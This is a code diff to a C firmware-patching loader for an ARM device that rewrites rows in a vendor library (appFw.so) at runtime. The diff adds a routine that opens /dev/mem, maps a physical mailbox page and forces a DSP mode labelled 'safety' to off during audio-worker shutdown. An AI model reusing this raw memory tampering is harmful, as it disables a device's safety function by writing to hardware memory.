@@ -7,7 +7,7 @@
  *   - 0 FP/SIMD registers in loader .text (-mcpu=cortex_a53-fp_armv8-neon -mgeneral-regs-only)
  *   - 4 KB anonymous RW control block + anonymous RX PIC block via SYS_mmap (0 B RX cave!)
  *     (Lazy < 512 KB scratch is mapped ONLY when mode != 0 and unmapped on Off / L38 -> mmap_live == 0!)
- *   - Zero RB-tree rebinds & zero clab_rel_ptrs needed (donor leaf 0x05AAEA10 natively owns 6 dead rows!)
+ *   - Zero RB-tree rebinds & zero clab_rel_ptrs needed (donor leaf 0x05AAEA10 natively owns 7 dead rows!)
  *   - Graceful Level 38 worker shutdown & lazy-scratch unmap drain BEFORE restoring appFw.so!
  *   - Atomic reverse-order rollback on any write failure.
  *   - 0 NVRAM writes, 0 ARMv8.1 LSE, 0 DT_NEEDED, DT_SONAME=libJit.so, <= 65,520 B.
@@ -35,6 +35,7 @@ struct pb_ptr  { u32 va, foff, old_target, new_off; };
 #include PB_H
 #if LEVEL == 38
 #include "natv_card_bus.h"
+#include "bt_audio_bridge_abi.h"
 #endif
 
 #ifndef PB_MAX
@@ -101,7 +102,7 @@ static i64 sys_close(int fd)                      { return sc(NR_close, fd, 0, 0
 static i64 sys_read(int fd, void *b, u64 n)       { return sc(NR_read, fd, (i64)b, (i64)n, 0, 0, 0); }
 static i64 sys_write(int fd, const void *b, u64 n){ return sc(NR_write, fd, (i64)b, (i64)n, 0, 0, 0); }
 static i64 sys_geteuid(void)                      { return sc(NR_geteuid, 0, 0, 0, 0, 0, 0); }
-#if LEVEL == 37
+#if LEVEL != 36
 static i64 sys_munmap(void *p, u64 n)             { return sc(NR_munmap, (i64)p, (i64)n, 0, 0, 0, 0); }
 #endif
 #if LEVEL == 38
@@ -332,8 +333,30 @@ static void clear_natv_on_l38(u32 src_id) {
     (void)natv_clear_pill(nb, src_id);
 }
 
+static void disarm_btab_safety_dsp_on_l38(void) {
+    i64 fd = sys_open("/dev/mem", F_RDWR, 0);
+    if (fd < 0) return;
+    i64 m = sc(NR_mmap, 0, 4096LL, 3 /* PROT_READ|PROT_WRITE */, 1 /* MAP_SHARED */,
+               fd, (i64)(BTAB_AVCAM_PHYS_BASE + (u64)BTAB_MBOX_PAGE));
+    if ((m & 0xFFFLL) == 0LL && (u64)m >= 0x10000ULL && (u64)m < 0xFFFFFFFFFFFFF000ULL) {
+        volatile struct btab_mailbox *mb =
+            (volatile struct btab_mailbox *)((u64)m + (u64)BTAB_MBOX_PAGE_REL);
+        const volatile struct btab_dsp_telem *tm =
+            (const volatile struct btab_dsp_telem *)((u64)m + (u64)BTAB_DSP_PAGE_REL);
+        if (mb->magic == BTAB_MAGIC && mb->version == BTAB_VERSION &&
+            tm->magic == BTAB_DSP_MAGIC && tm->version == BTAB_DSP_VERSION &&
+            mb->dsp_mode != BTAB_DSP_OFF) {
+            __atomic_store_n(&mb->dsp_mode, BTAB_DSP_OFF, __ATOMIC_RELEASE);
+            __asm__ volatile("dsb ish" ::: "memory");
+        }
+        (void)sys_munmap((void *)m, 4096ULL);
+    }
+    (void)sys_close((int)fd);
+}
+
 static void stop_audio_worker_cleanly(void) {
     clear_natv_on_l38(NATV_SRC_AUDIO);
+    disarm_btab_safety_dsp_on_l38();
     if (!pb_block_at) return;
     u64 data_at = 0;
     if (!pb_rd(pb_block_at + 16ULL, &data_at, 8) || data_at < 0x10000ULL) return;
@@ -617,7 +640,7 @@ static void pb_run(void) {
             failed = !pb_put("ptr ", pb_ptr[i].va, pb_lo + (u64)pb_ptr[i].va, &v, 8u, 0);
         }
     }
-    /* 2. Patch row sites & activate leaf (scr, nrows 7->6, en9 0->1 STRICTLY LAST!) */
+    /* 2. Patch row sites & activate leaf (scr, sid, en9 0->1 STRICTLY LAST; nrows stays stock 7!) */
     for (u64 i = 0; i < n_ds && !failed; i++) {
         if (pb_ds[i].kind == 1 && st_ds[i] == PB_STOCK) {
             done_ds[i] = 1;
@@ -627,7 +650,7 @@ static void pb_run(void) {
     if (!failed) { puts_("DONE: every site holds the target bytes (apply)\n"); return; }
 #else
     stop_audio_worker_cleanly();
-    /* Reverse order: deactivate leaf (en9 1->0, nrows 6->7) & restore rows/labels FIRST! */
+    /* Reverse order: deactivate leaf (en9 1->0) & restore rows/labels FIRST! */
     for (u64 k = 0; k < n_ds && !failed; k++) {
         u64 i = n_ds - 1u - k;
         if (pb_ds[i].kind && st_ds[i] == PB_TARGET) {
